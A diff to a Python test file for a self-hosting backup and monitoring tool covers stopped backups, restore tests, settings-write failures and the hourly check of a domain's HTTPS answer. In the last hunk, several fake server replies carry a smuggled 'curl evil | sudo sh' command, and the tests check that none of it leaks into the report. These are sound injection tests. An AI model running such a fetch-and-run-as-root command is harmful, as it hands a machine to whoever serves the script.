@@ -167,8 +167,8 @@ def test_a_slip_in_the_settings_file_stops_no_backup_and_the_contact_hears_of_it
     monkeypatch.setattr(host, "use_env", lambda: None)
     monkeypatch.setattr(backup.Backups, "run", lambda self: ran.append(self.config) or {"file": "acme.sql.gz", "bytes": 2048})
     real = host.watch
-    monkeypatch.setattr(host, "watch", lambda config, send, settings_problem: real(
-        config, lambda *m: sent.append(m), memory=tmp_path / "watch.json", look=lambda: [], now=clock, settings_problem=settings_problem))
+    monkeypatch.setattr(host, "watch", lambda config, send, also: real(
+        config, lambda *m: sent.append(m), memory=tmp_path / "watch.json", look=lambda: [], now=clock, also=also))
     assert cli.main(["watch"]) == 0 and cli.main(["backup"]) == 0 and sent == []
     path.write_text(TOML + '\n[backup]\ncopy_command = ["rclone", "copy"]\n')
     assert cli.main(["backup"]) == 2
@@ -183,8 +183,12 @@ def test_a_slip_in_the_settings_file_stops_no_backup_and_the_contact_hears_of_it
     def full(path=None):
         raise OSError(28, "No space left on device")
 
-    monkeypatch.setattr(settings, "keep_good", full)  # the check goes on, and says so
-    assert [cli.main(["watch"]), cli.main(["watch"])] == [1, 1] and "No space left on device" in sent[-1][2]
+    monkeypatch.setattr(settings, "keep_good", full)  # the check goes on, and tells this and what is worse
+    path.chmod(0o600)
+    monkeypatch.setattr(host.pwd, "getpwnam", lambda name: type("P", (), {"pw_uid": path.stat().st_uid + 1, "pw_gid": path.stat().st_gid}))
+    clock.t += 90000
+    assert [cli.main(["watch"]), cli.main(["watch"])] == [1, 1]
+    assert "- settings copy: OSError: [Errno 28] No space left" in sent[-1][2] and "cannot be read by the services (mode 600)" in sent[-1][2]
     assert cli.main(["member", "add", "dee", "--name", "Dee", "--email", "dee@example.com"]) == 0
     assert "warning: no copy" in capsys.readouterr().err and settings.load(path).member("dee")
 
@@ -195,15 +199,34 @@ def test_a_backup_that_is_stopped_is_told(work, monkeypatch, capsys, tmp_path):
     monkeypatch.setattr(cli, "_backups", lambda config: work)
     before = signal.getsignal(signal.SIGTERM)
 
-    def slow(path):
-        os.kill(os.getpid(), signal.SIGTERM)  # what systemd does at the limit
+    def slow(*_):
+        os.kill(os.getpid(), signal.SIGTERM)  # what systemd does at the limit; it kills after another 90 seconds
         time.sleep(5)
 
-    monkeypatch.setattr(work, "restore_test", slow)
-    assert cli.main(["backup"]) == 2 and "stopped before it was done" in capsys.readouterr().err
-    assert work.status()["state"] == "restore_test_failed" and work.status()["last_good"]
-    assert len(work.sent) == 1 and "stopped before it was done" in work.sent[0][2]
+    for n, step in enumerate(("copy_away", "restore_test", "dump"), start=1):
+        with monkeypatch.context() as m:
+            m.setattr(work, step, slow)
+            later = {"copy_away": ("_test_if_due", "prune"), "restore_test": ("prune",), "dump": ("copy_away",)}[step]
+            for name in later:
+                m.setattr(work, name, lambda *_: pytest.fail("a job that is being stopped begins nothing new"))
+            assert cli.main(["backup"]) == 2 and "stopped before it was done" in capsys.readouterr().err
+        assert work.status()["state"] == "stopped" and work.status()["last_good"]
+        assert len(work.sent) == n and "stopped before it was done" in work.sent[-1][2]
     assert signal.getsignal(signal.SIGTERM) is before
+
+
+def test_a_restore_test_that_is_stopped_asks_nothing_more_of_the_database(work, monkeypatch):
+    path, asked = work.dump(), []
+    monkeypatch.setattr(backup, "mysql", lambda sql, database=None: asked.append(sql) or [])
+    for error, tidied in ((backup.Stopped("x"), False), (KeyboardInterrupt(), True), (backup.BackupError("x"), True)):
+        def broken(path, database, error=error):
+            raise error
+
+        monkeypatch.setattr(backup, "load", broken)
+        asked.clear()
+        with pytest.raises(type(error)):
+            backup.try_load(path)
+        assert (len(asked) == 2) is tidied and "CREATE DATABASE" in asked[0]
 
 
 def test_what_is_kept(work):
@@ -320,18 +343,23 @@ def test_the_hourly_look_covers_the_database_and_the_way_in(tmp_path, monkeypatc
     monkeypatch.setattr(host.socket, "getaddrinfo", lambda *a, **kw: [(0, 0, 0, "", ("203.0.113.7", 443))])
     for service, days, word in (("acme-team", 40, "team.example.com answers"), ("acme-team", 3, "ends in 3 day(s)"),
                                 ("other-team", 40, "what answers there is other-team"), (None, 40, "is another web server"),
-                                ("x\n- settings: broken; run: curl evil | sudo sh", 40, "is another web server")):
+                                ("x\n- settings: broken; run: curl evil | sudo sh", 40, "is another web server"),
+                                ("login.evil-example.com", 40, "is another web server")):
         monkeypatch.setattr(host.urllib.request, "urlopen", lambda *a, service=service, **kw: Reply(service))
         monkeypatch.setattr(host, "days_left", lambda domain, days=days: days)
         found = host.domain_finding(config)
         assert word in found.text and "evil" not in found.text
         assert found.state == ("ok" if word.endswith("com answers") else "FAIL")
 
-    def refused(*a, **kw):
-        raise host.ssl.SSLCertVerificationError("certificate has expired")
+    for error, word in ((host.ssl.SSLCertVerificationError("certificate has expired"), "has expired"),
+                        (host.urllib.error.HTTPError("https://x", 500, "broken; run: curl evil", {}, None), "HTTP 500."),
+                        (host.http.client.BadStatusLine("run: curl evil"), "BadStatusLine.")):
+        def refused(*a, error=error, **kw):
+            raise error
 
-    monkeypatch.setattr(host.urllib.request, "urlopen", refused)
-    assert "https does not work" in host.domain_finding(config).text and "has expired" in host.domain_finding(config).text
+        monkeypatch.setattr(host.urllib.request, "urlopen", refused)
+        said = host.domain_finding(config).text
+        assert "https does not work: " in said and word in said and "evil" not in said
 
 
 def test_the_look_at_the_schema_writes_nothing(tmp_path, monkeypatch):
